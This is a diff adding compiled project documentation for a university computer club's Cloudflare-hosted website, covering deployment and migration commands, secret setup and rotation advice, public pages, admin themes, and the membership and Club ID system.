+repository; `wrangler.toml` supplies the D1/R2 bindings.
+
+### Option B — Direct upload with Wrangler
+
+```bash
+# Deploy static site + functions
+npx wrangler pages deploy . --project-name ndubcc
+```
+
+### One-time production setup
+
+```bash
+# 1. Apply the schema to the remote D1 database (fresh install)
+npx wrangler d1 execute ndubcc-db --remote --file=schema.sql
+
+# 2. Apply incremental migrations on an EXISTING database (in date order)
+npx wrangler d1 execute ndubcc-db --remote --file=migrations/2026-09-17-contact-messages.sql
+npx wrangler d1 execute ndubcc-db --remote --file=migrations/2026-09-18-mother-name-to-program.sql
+npx wrangler d1 execute ndubcc-db --remote --file=migrations/2026-09-19-event-code.sql
+npx wrangler d1 execute ndubcc-db --remote --file=migrations/2026-09-19-photo-framing.sql
+npx wrangler d1 execute ndubcc-db --remote --file=migrations/2026-09-21-admin-google-photo.sql
+npx wrangler d1 execute ndubcc-db --remote --file=migrations/2026-09-21-membership-verifications.sql
+npx wrangler d1 execute ndubcc-db --remote --file=migrations/2026-09-21-membership-payment.sql
+npx wrangler d1 execute ndubcc-db --remote --file=migrations/2026-09-23-membership-batch.sql
+npx wrangler d1 execute ndubcc-db --remote --file=migrations/2026-09-23-push-subscriptions.sql
+npx wrangler d1 execute ndubcc-db --remote --file=migrations/2026-09-25-admin-last-seen.sql
+npx wrangler d1 execute ndubcc-db --remote --file=migrations/2026-09-25-security-log.sql
+npx wrangler d1 execute ndubcc-db --remote --file=migrations/2026-09-26-event-rsvps.sql
+npx wrangler d1 execute ndubcc-db --remote --file=migrations/2026-09-26-executive-role.sql
+npx wrangler d1 execute ndubcc-db --remote --file=migrations/2026-09-27-event-payment.sql
+npx wrangler d1 execute ndubcc-db --remote --file=migrations/2026-09-28-event-venue.sql
+npx wrangler d1 execute ndubcc-db --remote --file=migrations/2026-09-28-guest-form.sql
+npx wrangler d1 execute ndubcc-db --remote --file=migrations/2026-09-29-nagad-number.sql
+npx wrangler d1 execute ndubcc-db --remote --file=migrations/2026-09-30-email-system.sql
+npx wrangler d1 execute ndubcc-db --remote --file=migrations/2026-09-30-graduated-cleanup.sql
+npx wrangler d1 execute ndubcc-db --remote --file=migrations/2026-10-01-certificate-generator.sql
+npx wrangler d1 execute ndubcc-db --remote --file=migrations/2026-10-01-remove-email-log-panel.sql
+npx wrangler d1 execute ndubcc-db --remote --file=migrations/2026-10-02-certificate-mail-status.sql
+npx wrangler d1 execute ndubcc-db --remote --file=migrations/2026-10-02-event-questions.sql
+npx wrangler d1 execute ndubcc-db --remote --file=migrations/2026-10-06-admin-passwordless.sql
+
+# 3. Create the production admin accounts (see seed-admins.sql for the pattern)
+npx wrangler d1 execute ndubcc-db --remote --command "INSERT OR IGNORE INTO users \
+  (email, password_hash, name, role, created_by) VALUES \
+  ('superadmin@ndub.edu.bd','s1$<salt>$<hash>','NDUBCC Super Admin','super_admin','system')"
+
+# 4. Set the QR-encryption secret
+npx wrangler pages secret put IDCARD_SECRET --project-name ndubcc
+
+# 5. Enable admin Web Push notifications (new application alerts):
+#    generate a VAPID key pair, then store the three values as secrets.
+#    The private key must NEVER be committed or shown to the frontend.
+node scripts/generate-vapid-keys.js
+npx wrangler pages secret put VAPID_PUBLIC_KEY  --project-name ndubcc
+npx wrangler pages secret put VAPID_PRIVATE_KEY --project-name ndubcc
+npx wrangler pages secret put VAPID_SUBJECT     --project-name ndubcc
+
+# 6. (Optional) Enable "Sign in with Google" on the admin login page:
+#    Google Cloud Console -> APIs & Services -> Credentials -> Create
+#    OAuth client ID (type "Web application", Authorized JavaScript
+#    origin: https://ndubcc.pages.dev), then store the client ID as a Pages
+#    secret and redeploy:
+#
+#      npx wrangler pages secret put GOOGLE_CLIENT_ID --project-name ndubcc
+#
+#    Admins who sign in with Google get their real Google profile photo in
+#    the dashboard. The public client-side login page gets the client ID from
+#    /api/admin/config (this public exposure is intentional for Google Sign-In).
+
+# 7. (Optional) Enable the Gmail API email system (membership confirmation,
+#    event confirm/reject/refund, password-reset OTP). Follow
+#    docs/10-NDUBCC_Gmail_API_Google_OAuth_Setup.md, then set the five secrets:
+npx wrangler pages secret put GMAIL_OAUTH_CLIENT_ID     --project-name ndubcc
+npx wrangler pages secret put GMAIL_OAUTH_CLIENT_SECRET --project-name ndubcc
+npx wrangler pages secret put GMAIL_ENCRYPTION_KEY      --project-name ndubcc
+npx wrangler pages secret put GMAIL_FROM_EMAIL          --project-name ndubcc
+npx wrangler pages secret put GMAIL_FROM_NAME           --project-name ndubcc
+#    ... then sign in as a super admin -> My Account -> Email Settings ->
+#    Connect Gmail -> Send a test email.
+
+# 8. (Optional) Deploy the weekly graduated-member cleanup Worker. It reuses
+#    the same D1/R2 bindings by ID. Keep GRADUATED_MEMBER_CLEANUP_DRY_RUN=true
+#    for at least one cycle and check the reports in Admin -> Messages.
+bash ../workers/cleanup-worker/build.sh
+cd ../workers/cleanup-worker && npx wrangler deploy && cd -
+
+# 9. Verify bindings/vars in the Pages dashboard (D1: DB, R2: MEDIA,
+#    PUBLIC_BASE_URL, IDCARD_VALID_YEARS=4)
+```
+
+> ⚠️ Never store plaintext passwords — hashes are always
+> `s1$<salt>$<sha256(salt:password)>` generated out-of-band.
+
+## ⚠️ Rotate any previously hardcoded secrets immediately
+
+If any secret was ever committed in git history — even briefly — that value is still
+recoverable from past commits, so deleting it from the current tree is not enough.
+
+Rotate any previously hardcoded secret immediately, including:
+
+- OAuth client secrets (`GMAIL_OAUTH_CLIENT_SECRET`, any Google OAuth client secrets)
+- Encryption keys (`GMAIL_ENCRYPTION_KEY`, `IDCARD_SECRET`)
+- Private keys (`VAPID_PRIVATE_KEY`, any service-account private keys)
+- API keys, tokens, or connection strings that may have appeared in commits, logs, or config
+- Any database URL or service-role credential that may have been checked in
+
+Recommended order:
+
+1. Rotate the secret in the provider console / key management UI.
+2. Update the live environment (Cloudflare Pages secrets / Worker secrets / `.dev.vars`).
+3. Re-deploy so the old value is no longer used anywhere.
+4. Revoke or reissue any derived credentials that may have been issued under the old secret
+   (for example, a new Gmail refresh token after rotating `GMAIL_ENCRYPTION_KEY`).
+5. Then decide whether and how to clean up history/backups per your own retention policy.
+
+Treat any committed secret as already compromised.
+
+Live Website 👉 [ndubcc.pages.dev](https://ndubcc.pages.dev/)
+
+
+## 🎨 Themes for the Admin Dashboard
+
+The dashboard ships with **29 themes** — pick yours at **Admin → Themes**
+(`/admin/themes.html`). A theme is personal to each admin's browser
+(localStorage `ndubcc-admin-skin` → `data-skin` + lazily-injected CSS) and
+never affects other admins or the public site. Dark-only / light-only themes
+pin the mode; the rest follow the light/dark toggle. Each theme is a single
+CSS file in [`Computer-Club/admin/assets/themes/`](Computer-Club/admin/assets/themes/).
+
+Logo-inspired additions (both with light **and** dark palettes plus
+responsive drawer/phone polish):
+
+- **Club-Logo** — painted from the
+  [NDUBCC logo](Computer-Club/assets/img/NDUBCC-Logo.png) color combination
+  (orange `#E45424` · charcoal `#545454` · white · blue-gray `#9cb4b4`)
+- **NDUB-Logo** — painted from the
+  [NDUB university logo](Computer-Club/assets/img/ndubLogo.png) palette
+  (sky blue `#0cb4e4` · amber `#fcb40c` · tan · light blue · lime)
+
+Theme catalogue: [`docs/02-Public-Pages.md`](docs/02-Public-Pages.md#theme-catalogue). The source-of-truth list is kept once in the docs guide.
+
+
+
+## 📚 Docs & Guides
+
+| Guide | What it covers |
+|---|---|
+| [`docs/02-Public-Pages.md`](docs/02-Public-Pages.md) | Public pages and admin personalization |
+| [`docs/03-Membership System.md`](docs/03-Membership-System.md) | Membership applications, Club IDs and verification |
+| [`docs/04-IDCard-Generator.md`](docs/04-IDCard-Generator.md) | ID-card & verification walkthrough |
+| [`docs/06-Event-RSVP-Guide.md`](docs/06-Event-RSVP-Guide.md) | RSVP concept + door check-in (incl. rejections, refunds, registration answers) |
+| [`docs/07-Certificate Generator.md`](docs/07-Certificate%20Generator.md) | Certificate generator: architecture, fonts, coordinates, troubleshooting |
+| [`docs/09-EMAIL_SYSTEM.md`](docs/09-EMAIL_SYSTEM.md) | Automated Gmail email system: triggers, templates, statuses, retries |
+| [`docs/10-NDUBCC_Gmail_API_Google_OAuth_Setup.md`](docs/10-NDUBCC_Gmail_API_Google_OAuth_Setup.md) | Gmail API + OAuth configuration |
+| [`docs/11-Graduated-Member-Cleanup.md`](docs/11-Graduated-Member-Cleanup.md) | Graduated-member cleanup |
+| [`docs/12-ONBOARDING_TOUR.md`](docs/12-ONBOARDING_TOUR.md) | Admin onboarding tour |
+| [`docs/08-APP_CONFIG_GUIDE.md`](docs/08-APP_CONFIG_GUIDE.md) | App configuration and Gmail token lifecycle |
+| [`docs/13-Domain-Setup.md`](docs/13-Domain-Setup.md) | Custom-domain setup |
+| [`docs/14-SEO-Guide.md`](docs/14-SEO-Guide.md) | SEO playbook |
+| [`docs/SECURITY-AUDIT-COMBINED.md`](docs/SECURITY-AUDIT-COMBINED.md) | Combined historical security findings |
+| [`Computer-Club/admin/assets/themes/README.md`](Computer-Club/admin/assets/themes/README.md) | Theme picker notes; the full catalogue is maintained in `docs/02-Public-Pages.md` |
+| [`docs/README.md`](docs/README.md) | Complete numbered documentation index |
+
+
+## 👥 Contributors
+
+* [@Istiaq-Alam](https://github.com/Istiaq-Alam) (Design & Maintainer)
+<br>Technology & Design Secretary,
+<br>12th Committee NDUB Computer Club
+
+## 📜 License
+
+This project uses the proprietary commercial licensing notice in [LICENSE](LICENSE). Third-party components retain their own licenses.
+
+## 🏆 Acknowledgements
+
+* Notre Dame University Bangladesh — Department of Computer Science & Engineering
+* NDUB Computer Club Members & Advisors
+* Open Source Community 🚀
+
+
+<div class="pagebreak"></div>
+
+<a id="source-document-2"></a>
+
+# Source document 2: `docs/02-Public-Pages.md`
+
+# Public Content Pages & Admin Personalization
+
+> Added during the October 2026 documentation audit. These features exist in the
+> deployed site but had no description anywhere in `docs/` — this guide fills
+> that gap. Everything matches the code as shipped in this edition.
+
+The admin-facing workflows (membership, RSVP, check-in, certificates, …) are
+covered by [`PROJECT_WORKFLOW_ADMIN_MANUAL.md`](PROJECT_WORKFLOW_ADMIN_MANUAL.md)
+and the specialist guides. This file documents the remaining public
+"content" pages plus two personalization admin screens that were easy to
+overlook.
+
+---
+
+## 1. Club Gallery — `/pages/gallery.html`
+
+The main photo gallery. It renders a **grid of album cards** (cover image +
+photo count), and clicking an album opens it in-page with a **"All Albums"**
+back button; the fullscreen slideshow/slider is injected by
+`assets/js/main.js` (`NDUBCCGallery`).
+
+Albums come from **two sources**, merged newest-first, dynamic albums above
+static ones:
+
+![Club Gallery album grid — event albums and legacy static albums side by side](screenshots/pg-01-gallery-album-grid.png)
+
+| Source | Where the photos live | Managed from |
+|---|---|---|
+| **Event albums (dynamic)** | D1 `event_gallery` rows pointing at R2 image keys | Admin dashboard — upload photos to an event's gallery (see the Events section of the admin manual). These match public events by slug |
+| **Legacy static albums** | Plain files in the repo under `/programs` and `/assets` | Edit repo folders + re-run the manifest script (below) |
+
+### Maintenance notes
+
+- The static album list is **auto-generated**: `assets/js/gallery-manifest.js`
+  says *"DO NOT EDIT"* at the top. To add/remove photos in a static album,
+  copy them into the album folder and re-run
+  `node scripts/build-gallery-manifest.mjs`, then commit & deploy — **no HTML
+  edits needed**. Album titles/categories/dates live in the `ALBUMS` list
+  inside that script.
+- Static albums need **no D1/R2**, so they always render — even when the API
+  is unreachable, the gallery page still shows them (the event albums fail
+  silently).
+- Filenames with spaces (e.g. `picn 1.webp`) are safe: the page encodes each
+  path with `encodeURI`.
+- Both `/pages/gallery.html` and `/pages/gallery24.html` are in `sitemap.xml`.
+
+---
+
+## 2. Club Gallery 2024 — `/pages/gallery24.html`
+
+A **standalone static archive** of the 2024 season albums at
+`https://ndubcc.pages.dev/gallery-2024`. Same look-and-feel as the main
+gallery (shared CSS/JS), but its content is entirely static in the HTML —
+no D1/R2 involvement. Keep it as a frozen year snapshot; new seasons go into
+the dynamic/main gallery instead of this page.
+
+![Club Gallery 2024 archive — static album page at /gallery-2024](screenshots/pg-02-gallery-2024-archive.png)
+
+---
+
+## 3. Club Activities — `/pages/activities.html`
+
+A **curated record wall** of club activities at
+`https://ndubcc.pages.dev/pages/activities`. Each activity is a static card
+(cover photo, emoji title, description, date) that links to the matching
+**program page** under `/programs/…` (seminars, activities, picnic, CSE FEST).
+
+To feature a new activity on the homepage gallery of records, edit the cards
+in `Computer-Club/pages/activities.html` — copy an existing
+`<div class="col-lg-4 col-md-6">…</div>` block, swap the image, text, date and
+link. There is no database behind this page by design (it also always
+renders offline).
+
+![Club Activities — curated record cards linking to program pages](screenshots/pg-03-activities-records.png)
+
+---
+
+## 4. Full public-page screenshot tour (October 2026)
+
+Every public page of the site, captured at 1440×900 from the live
+`https://ndubcc.pages.dev`. Use these as the visual reference for what each
+page looks like; content under the images is live (events, highlights,
+committee) and changes with the database.
+
+### Main pages
+
+![Home — hero, club intro, featured programs and stats](screenshots/pg-07-home.png)
+
+![About — mission, history and club story](screenshots/pg-08-about.png)
+
+![Events — public event list driven by D1](screenshots/pg-09-events.png)
+
+![Event detail — banner, description, gallery, RSVP booking](screenshots/pg-10-event-detail.png)
+
+![Highlights — markdown posts with popup visibility control](screenshots/pg-11-highlights.png)
+
+![Committee — current executive committee grid (API-driven)](screenshots/pg-12-committee.png)
+
+![Join Now — membership application form with PDF, photo and signature uploads](screenshots/pg-13-joinnow.png)
+
+![Registration — event session registration page](screenshots/pg-14-registration.png)
+
+![Contact — message form that lands in Admin → Messages with push notification](screenshots/pg-15-contact.png)
+
+![ID-card verification — public card check page (any /verify/<token>)](screenshots/pg-16-id-verify.png)
+
+![Offline — branded service-worker fallback page](screenshots/pg-17-offline.png)
+
+![404 — branded not-found page](screenshots/pg-18-404.png)
+
+### CSE FEST 2026 (hub + contest pages)
+
+![CSE FEST 2026 hub — program index page](screenshots/pg-19-cse-fest-hub.png)
+
+![Fest Starting — inauguration program page](screenshots/pg-20-fest-starting.png)
+
+![IUPC — intra-university programming contest page](screenshots/pg-21-fest-iupc.png)
+
+![STEM Olympiad — contest program page](screenshots/pg-22-fest-stem-olympiad.png)
+
+![Photography Contest — fest program page](screenshots/pg-23-fest-photography.png)
+
+![eFootball — gaming contest program page](screenshots/pg-24-fest-efootball.png)
+
+![NFS — gaming contest program page](screenshots/pg-25-fest-nfs.png)
+
+### Seminar pages
+
+![Cyber Security Seminar — program page](screenshots/pg-26-seminar-cyber-security.png)
+
+![Think Like a Coder — competitive-programming intro seminar page](screenshots/pg-27-seminar-think-like-a-coder.png)
+
+![Careers in Web Development — seminar program page](screenshots/pg-28-seminar-web-dev.png)
+
+![Complex Engineering Problems — seminar program page](screenshots/pg-29-seminar-complex-eng-problems.png)
+
+![Programming Language — seminar program page](screenshots/pg-30-seminar-programming-language.png)
+
+### Activities & picnic
+
+![Crack The Code — programming contest activity page](screenshots/pg-31-activity-crack-the-code.png)
+
+![Competitive Programming Class — recurring class activity page](screenshots/pg-32-activity-cp-class.png)
+
+![Picnic 2025 — club picnic program page](screenshots/pg-33-picnic-25.png)
+
+> These static program pages are hand-maintained HTML under
+> `Computer-Club/programs/…` — they survive offline and are listed in
+> `sitemap.xml`; the *dynamic* event pages at `/events/<slug>` come from D1
+> via the Events manager instead.
+
+---
+
+## 5. Event Calendar & Subscribe-to-Calendar — `events.html` + `event.html`
+
+> Added 18 October 2026. Purely additive: the events page renders **exactly as
+> before** until a visitor toggles the calendar on.
+
+### Calendar view
+
+Two buttons join the category quick-link row on the public Events page:
+
+- **📅 Calendar view** — reveals a month-grid view (⟨/⟩ move between months,
+  `today` is ringed). Posted (D1) events with an `event_date` render as
+  **colored all-day chips** (color = event category) that open the event page
+  on click. Chips are capped at 3 per cell with a `+N more` marker.
+- **🔔 Subscribe to events** — opens the popover below: copy the feed URL (or
+  download the whole feed as a `.ics` file) and paste it into Google Calendar,
+  Apple Calendar or Outlook. From then on **every published event appears and
+  refreshes automatically in the member's own calendar app** — apps poll the
+  feed up to once per day; reminders are the calendar app's own.
+
+![Events page — Calendar view toggled on, chips colored by category](screenshots/pg-34-events-calendar-view.svg)
+
+![Subscribe popover — reusable feed URL with copy/download](screenshots/pg-35-events-subscribe-popover.svg)
+
+### Add-to-Calendar on event pages
+
+Between the event body and the footer sits a small bar (only shown after the
+event loads successfully): **Add to my calendar** downloads a one-event
+`.ics` file for **this** event; **Subscribe to all events** points at the
+same reusable feed.
+
+### The two public feed endpoints
+
+| Endpoint | Audience | Content |
+|---|---|---|
+| `GET /api/public/events/calendar.ics` | Everyone (anonymous) | All events with a date from the last 60 days onward (≤ 500) — the **subscribe** feed |
+| `GET /api/public/events/<slug>/calendar.ics` | Everyone (anonymous) | One event, by **slug** or `NDUBCC-EVT-####` Event-ID |
+
+Both are served as `text/calendar; charset=utf-8` with CDN caching
+(`Cache-Control: public, max-age=1800`) — no auth, no cookies (calendar apps
+can't authenticate), and read-only over the exact data events.html already
+shows publicly. Events carry only a **date** in D1, so every event is emitted
+as an **all-day** `VEVENT`; the `UID` is derived from the event slug and
+therefore **stable across edits**, which is what lets calendar apps update an
+entry instead of duplicating it.
+
+### Behavior notes & limitations
+
+- Deleting an event makes it disappear from the feed (the club has no
+  "cancelled" event state in D1); some calendar apps keep a copy of entries
+  they've already pulled — a genuinely cancelled event should be removed from
+  the Events manager a few days ahead, since subscriber apps refresh up to
+  once a day.
+- The grid shows the **posted (D1) events**; the legacy static program pages
+  under `/programs/**` carry no real dates and are intentionally not in the
+  grid (the subscribe feed covers D1 events too).
+- Mobile: category row + toggles wrap naturally, calendar cells shrink on the
+  small-screen breakpoint — every element respects the existing page design
+  system and never touches existing styles.
+
+## 6. Admin Themes — `/admin/themes.html`
+
+The admin personalization screen ("**Themes**" in the sidebar):
+
+- A grid of skin cards, each showing the theme's own screenshot from
+  `/admin/assets/themes/screens/<id>.png` (e.g. `nebula.png`); dropping a newer
+  PNG at that path replaces the preview with no code change. The swatch mock
+  painted from the theme's tokens stays underneath as the fallback when a
+  screenshot is missing. Skins are plain CSS files at
+  `/admin/assets/themes/<id>.css`.
+- **Premium skins** are flagged `premium: true` in the `NDUBSkins` registry
+  (`assets/admin.js`) — the Club-Logo and Vertex One branded skins plus the six
+  2026 showcase designs (Liquid Glass, Neumorphism, Hyperrealism, Brutalism,
+  Bento Grid, 3D Interfaces). The picker badges them "Premium" with a gold chip
+  and lists them first; everything else keeps its previous order.
+- Actions per card: preview screenshot, apply-on-click; the active card gets a
+  check badge and brand-tinted border.
+- **Personal per browser only** — stored in `localStorage`
+  (`ndubcc-admin-theme` for light/dark, `ndubcc-admin-skin` for the skin) and
+  never affects other admins or the public website.
+- Light/dark mode is applied **before first paint** on every admin page via a
+  small inline script (no white flash), and follows the OS preference until
+  the admin chooses explicitly.
+- Dark-only and light-only skins set the mode for you; a small dot row on each
+  card shows which modes a skin supports.
+
+### Theme catalogue
+
+The picker includes the built-in Default appearance plus 28 custom skins (29
+choices total). ⭐ marks the Premium skins, which the picker lists first. The
+catalogue below records each skin's style and supported mode; custom skins are
+the CSS files in `/admin/assets/themes/`.
+
+| Theme | Style | Dark/Light | Stylesheet |
+|---|---|---|---|
+| **Default** | Default current theme | 🌙/☀️ Both | Built-in |
+| **Nebula** | Futuristic, deep-space, elegant | 🌙 Dark | `nebula.css` |
+| **Aurora** | Vibrant gradients, modern | 🌙/☀️ Both | `aurora.css` |
+| **Obsidian** | Premium, minimal, high-contrast | 🌙 Dark | `obsidian.css` |
+| **Lumina** | Clean, bright, professional | ☀️ Light | `lumina.css` |
+| **CyberCore** | Tech/cybersecurity aesthetic | 🌙 Dark | `cybercore.css` |
+| **Nova** | Modern, energetic, clean | 🌙/☀️ Both | `nova.css` |
+| **Vertex** | Sharp, professional, geometric | 🌙/☀️ Both | `vertex.css` |
+| **Quantum** | Futuristic developer/AI aesthetic | 🌙 Dark | `quantum.css` |
+| **Nimbus** | Soft, clean, cloud-inspired | ☀️ Light | `nimbus.css` |
+| **Spectra** | Colorful, dynamic, modern | 🌙/☀️ Both | `spectra.css` |
+| **Eclipse** | Sophisticated dark interface | 🌙 Dark | `eclipse.css` |
+| **Solara** | Warm, bright, elegant | ☀️ Light | `solara.css` |
+| **Monolith** | Minimal, strong, professional | 🌙 Dark | `monolith.css` |
+| **Prism** | Colorful glassmorphism | 🌙/☀️ Both | `prism.css` |
+| **Pulse** | Energetic dashboard with subtle animations | 🌙/☀️ Both | `pulse.css` |
+| **Matrix** | Hacker/terminal-inspired | 🌙 Dark | `matrix.css` |
+| **Zenith** | Premium, clean, executive | 🌙/☀️ Both | `zenith.css` |
+| **Fusion** | Blended colors + modern UI | 🌙/☀️ Both | `fusion.css` |
+| **Titan** | Bold, powerful administrative UI | 🌙 Dark | `titan.css` |
+| ⭐ **Club-Logo** | NDUBCC club logo palette · orange & charcoal | 🌙/☀️ Both | `clublogo.css` |
+| **NDUB-Logo** | NDUB university logo · sky blue & amber | 🌙/☀️ Both | `ndublogo.css` |
+| ⭐ **Vertex One** | Corporate + technical | 🌙/☀️ Both | `vertexone.css` |
+| ⭐ **Liquid Glass** | iOS-style frosted glass · capsule controls, floating nav | 🌙/☀️ Both | `liquidglass.css` |
+| ⭐ **Neumorphism** | Soft extruded UI · lavender field, dual-shadow depth | 🌙/☀️ Both | `neumorph.css` |
+| ⭐ **Hyperrealism** | Photographic depth · grain, chrome and vignette | 🌙 Dark | `hyperreal.css` |
+| ⭐ **Brutalism** | Concrete & ink · hard edges, zero radius, monospace | ☀️ Light | `brutalist.css` |
+| ⭐ **Bento Grid** | Modular tiles · teal glow, violet accent tiles | 🌙 Dark | `bento.css` |
+| ⭐ **3D Interfaces** | Volumetric depth · blue to purple, perspective hover | 🌙 Dark | `threed.css` |
+
+All skins drive the same components from one token set (`--radius-card`,
+`--border-width`, `--shadow-card`, `--hover-lift`, `--motion-ease`, …), so the
+button anatomy, table glass (`--table-alpha` / `--table-blur`), profile-image
+shape (`--avatar-shape`) and page texture (`--page-texture`) follow the active
+skin without per-theme page CSS. On phones the skins drop their expensive
+effects (fixed page texture, backdrop blur behind scrolling panels) so scrolling
+stays at 60 fps; the pinned topbar keeps its frost.
+
+Skins can also paint a **photographed page field**: the theme sets
+`--field-photo` (a scrim gradient plus a JPG) and the shared `body` background
+in `admin.css` places it under the skin's pattern and glows. The source art lives
+in `assets/themes/background/`, each with a 1600 px desktop copy and a 760 px
+portrait phone copy (`<art>-1600.jpg` / `<art>-phone.jpg`). Liquid Glass,
+Brutalism, Bento Grid, Hyperrealism, 3D Interfaces, Matrix, Neumorphism,
+Vertex One and Club-Logo use their own art; the rest of the catalogue falls back
+to the flat token field.
+
+![Admin Themes skin grid with mini dashboard previews](screenshots/pg-05-admin-themes.png)
+
+## 7. Admin My Account — `/admin/account.html`
+
+"**My Account**" in the sidebar is the signed-in admin's personal settings:
+
+- **Change own password** (see the account-safety rules in
+  [`PROJECT_WORKFLOW_ADMIN_MANUAL.md`](PROJECT_WORKFLOW_ADMIN_MANUAL.md) §4.3).
+- **Email settings** — visible to **Super Admin** accounts only. Admin email
+  is discovered on each user's `ndubcc_email_settings` keys; the
+  [Gmail OAuth setup guide](10-NDUBCC_Gmail_API_Google_OAuth_Setup.md) describes
+  the underlying pairing.
+- Account admins activate their own access through the login page flows
+  (`New Admin?` / passwordless reset); this page is where they manage  the password afterwards.
+
+![Admin My Account — own password change and Super Admin email settings](screenshots/pg-06-my-account.png)
+
+---
+
+## Related files (quick reference)
+
+| Path | Purpose |
+|---|---|
+| `Computer-Club/pages/gallery.html` | Main gallery (dynamic + static albums) |
+| `Computer-Club/pages/gallery24.html` | Static 2024 archive |
+| `Computer-Club/pages/activities.html` | Curated activity record cards |
+| `Computer-Club/pages/p-committee.html` | Previous-committee page shell (content slot empty) |
+| `Computer-Club/assets/js/gallery-manifest.js` | Auto-generated static album manifest |
+| `Computer-Club/scripts/build-gallery-manifest.mjs` | Regenerates the manifest |
+| `Computer-Club/admin/themes.html` | Admin skin picker |
+| `Computer-Club/admin/account.html` | My Account (password, email settings) |
+| `Computer-Club/events.html` | Public events list + calendar view + subscribe feed |
+| `Computer-Club/event.html` | Event detail page incl. add-to-calendar bar |
+| `Computer-Club/functions/lib/ics.js` | iCalendar feed builder (all-day events) |
+| `Computer-Club/sitemap.xml` | Lists all four public pages above |
+
+
+<div class="pagebreak"></div>
+
+<a id="source-document-3"></a>
+
+# Source document 3: `docs/03-Membership-System.md`
+
+# NDUBCC Membership System
+
+This guide explains how an application becomes an approved membership, how the
+system assigns a Club ID, and how the membership fee, ID card and public QR
+verification fit together.
+
+## Membership lifecycle
+
+```text
+Join Now form → Pending application → admin review → Approved + Club ID
+                                            └────→ Rejected
+Approved + first ID-card issuance → verification QR credential
+Fee marked paid + card credential → one membership confirmation email
+```
+
+Applicants sign in through Google on **Join Now** and submit their name, NDUB
+email, Student ID, program, admission semester/batch, registration PDF, photo
+and signature. The browser sends the Google ID token with the application; the
+server verifies Google's signature and token claims and requires the verified
+NDUB email to match the application email. The token is used for this check and
+is not stored. The application is stored with `pending` status; uploaded files
+are kept in R2 and linked from the membership record. Admins review applications
+from **Admin → Membership** (`/admin/membership.html`). The **Pending** tab is
+the review queue; the **All**, **Approved** and **Rejected** tabs show the
+other status subsets.
+
+![Admin Membership page showing the application list and status tabs](screenshots/membership.png)
+
+### Review and decide
+
+1. Open the Pending tab and inspect the applicant, Student ID, uploaded files,
+   fee state and any existing card/verification status.
+2. Open an application to inspect its full details and uploaded documents.
+3. Approve a valid applicant or reject the application. Approval creates the
+   member's Club ID; rejection leaves no active membership credential.
+4. Mark the fee **PAID** only after the offline payment has been received and
+   checked. The action is audited with the admin identity and timestamp. The
+   payment toggle is separate from application approval.
+5. Export the member list as **CSV** or **XLSX** when a complete list is needed.
+   Both files use these columns in order: **Member Name**, **Student ID**,
+   **Club ID**, **Batch**, **NDUB Mail**, **Phone number**, **Admitted
+   Semester**, **ID card Status**, **created_at**. Rows are sorted by batch
+   ascending, then Student ID ascending. Export access is permission-gated;
+   executive downloads require password confirmation and are audited.
+
+## Club ID format
+
+Club IDs are deterministic identifiers derived from the NDUB Student ID,
+admission semester and batch:
+
+```text
+CC + admission year (2 digits) + expiry year (2 digits)
+   + batch year (2 digits) + final 5 digits of Student ID
+```
+
+For example, a member admitted in Fall 2022, in batch CSE-20, with a Student ID
+ending in `10005` receives `CC22262010005`: admission year `22`, membership
+expiry year `26`, batch year `20`, and Student ID suffix `10005`. Membership
+expires on **31 December of the fourth year after admission**. Batch formats
+such as `CSE-22`, `cse22`, `CSE 22` and `22` normalize to the same batch year.
+The generated value is stable for an application; it is not based on the
+current date. For older rows with no parseable semester, the batch year is used
+as the admission-year fallback.
+
+The Club ID is a convenient public membership identifier, not a password or
+verification secret. Event RSVP validates a member's Club ID together with
+their NDUB email; the QR verification token is a separate random credential.
+
+## Fee and membership confirmation email
+
+Membership fees are recorded as **PAID/UNPAID** in the admin list after the
+club receives payment offline. When an approved member has both a paid fee and
+an issued ID-card verification credential, the system sends one confirmation
+email containing their Club ID, validity date and an inline QR for the same
+verification URL printed on the card. It does not attach the card PDF: card
+layout/printing happens in the admin browser. The email status and permitted
+resend action appear in the Membership table.
+
+![Membership confirmation email preview with Club ID and QR](screenshots/membership-email-check.png)
+
+See [`09-EMAIL_SYSTEM.md`](09-EMAIL_SYSTEM.md) for delivery triggers, retry
+behavior and email templates.
+
+## ID cards and verification
+
+An approved member can receive an ID card from **Admin → Membership → ID Card**
+or **Admin → ID Cards**. The card's front identifies the member; the reverse
+contains the QR code and Club ID. The QR encodes only an official URL with a
+random token—not the member's phone, email, Student ID or other profile data.
+
+The first card issuance creates a verification credential in
+`membership_verifications`. Reprints reuse the existing token so they keep
+matching the already-printed card. An explicit replacement creates a new
+credential and invalidates the old QR as `replaced`; revocation and restoration
+are admin actions. Anyone scanning the QR visits the public NDUBCC verification
+page, which checks the token against the server-side record and shows a status
+such as **VERIFIED MEMBER**, **MEMBERSHIP EXPIRED**, **CARD REVOKED**,
+**CARD REPLACED** or **INVALID**. Only limited member identity and validity
+information is displayed; contact information and uploaded application files
+remain private.
+
+![Public NDUBCC ID-card verification result page](screenshots/pg-16-id-verify.png)
+
+For the card-generation steps, photo framing, printing, validity rules, and
+revoke/restore/replace procedures, see the illustrated
+[ID Card & QR Verification guide](04-IDCard-Generator.md).
+
+## Data and access boundaries
+
+- Membership email ownership is checked server-side using the submitted
+  Google ID token; browser-side decoding is only for display and form flow.
+- Membership records live in D1; uploaded registration files, photos and
+  signatures live in R2.
+- Verification tokens are stored as a hash and encrypted token material; the
+  public verifier resolves a scanned token server-side.
+- A QR scan records verification time/count only; it does not identify or
+  track the person who scanned it.
+- Admin pages and management actions require an authenticated account and the
+  corresponding membership permission. Executives may receive a restricted,
+  privacy-limited view; they do not automatically receive sensitive file,
+  payment or mutation access.
+- A graduated-member cleanup process exists separately and is conservative;
+  see [`11-Graduated-Member-Cleanup.md`](docs/11-Graduated-Member-Cleanup.md).
+
+## Related guides
+
+- [ID Card & QR Verification](docs/04-IDCard-Generator.md)
+- [Event RSVP & Check-in](docs/06-Event-RSVP-Guide.md)
+- [Automated Email System](docs/09-EMAIL_SYSTEM.md)
+- [Graduated Member Cleanup](docs/11-Graduated-Member-Cleanup.md)
+
+
+<div class="pagebreak"></div>
+
+<a id="source-document-4"></a>
+
+# Source document 4: `docs/04-IDCard-Generator.md`
+
+# ID Card & QR Verification — User Guide
+
+Step-by-step guide for using the NDUBCC Membership ID Card system with QR verification.
+
+> **Quick links**
+> - Public verification page: `https://ndubcc.pages.dev/verify`
+> - Admin dashboard: `https://ndubcc.pages.dev/admin/`
+> - ID-card generator (membership): `https://ndubcc.pages.dev/admin/bulk-idcard.html`
